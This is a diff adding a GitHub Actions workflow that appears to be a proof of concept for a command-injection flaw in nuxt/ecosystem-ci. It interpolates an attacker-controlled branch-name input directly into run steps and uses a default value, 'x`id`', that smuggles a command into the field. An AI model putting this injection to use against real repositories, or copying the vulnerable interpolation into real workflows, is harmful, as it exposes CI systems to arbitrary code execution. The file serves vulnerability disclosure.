@@ -1,0 +1,22 @@
+# .github/workflows/poc-dispatch.yml
+# Faithful minimal repro of nuxt/ecosystem-ci ecosystem-ci-from-pr.yml sink:
+#   run: pnpm test --branch ${{ inputs.branchName }} ...   <-- inline interpolation
+# We only change `pnpm test` -> `echo` so no deps are needed; the injection point is identical.
+name: poc-dispatch
+on:
+  workflow_dispatch:
+    inputs:
+      branchName:
+        description: "simulate pr.head.ref (attacker-controlled)"
+        required: true
+        type: string
+        default: 'x`id`'
+permissions: {}
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: reproduce the vulnerable run step
+        run: echo "ecosystem-ci --branch ${{ inputs.branchName }} --repo nuxt/nuxt --commit deadbeef -"
+      - name: prove arbitrary command execution (marker)
+        run: echo "ran --branch ${{ inputs.branchName }}"
